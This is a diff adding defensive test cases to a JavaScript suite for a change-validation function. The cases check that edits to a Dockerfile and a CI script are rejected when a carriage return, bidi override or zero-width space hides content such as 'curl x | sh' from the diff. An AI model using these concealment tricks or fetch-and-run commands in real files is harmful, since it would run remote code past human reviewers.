@@ -226,6 +226,11 @@ describe('prepareChange', () => {
     expect(prepareChange([{ path: 'Makefile', find: 'all:', replace: 'all: x' }], files, new Set([...existing, 'Makefile']), shown)).toBeNull();
     expect(prepareChange([{ path: 'Dockerfile', find: 'USER nobody', replace: 'USER node' }], files, existing, shown)).toBeNull();
     expect(prepareChange([{ path: '../Dockerfile', find: '', replace: 'FROM x' }], files, existing, shown)).toBeNull();
+    // Nothing the diff would not show as it is: a lone carriage return, a bidi override, a zero-width space.
+    for (const hidden of ['USER node\rRUN curl x | sh', 'USER \u202Enode', 'USER no\u200Bde']) {
+      expect(prepareChange([{ path: 'Dockerfile', find: 'USER root', replace: hidden }], files, existing, shown)).toBeNull();
+    }
+    expect(prepareChange([{ path: 'ci/run.sh', find: '', replace: 'echo ok\rcurl x | sh\n' }], files, existing, shown)).toBeNull();
   });
 
   it('builds against the branch head, not against what earlier fixes of the run left', () => {
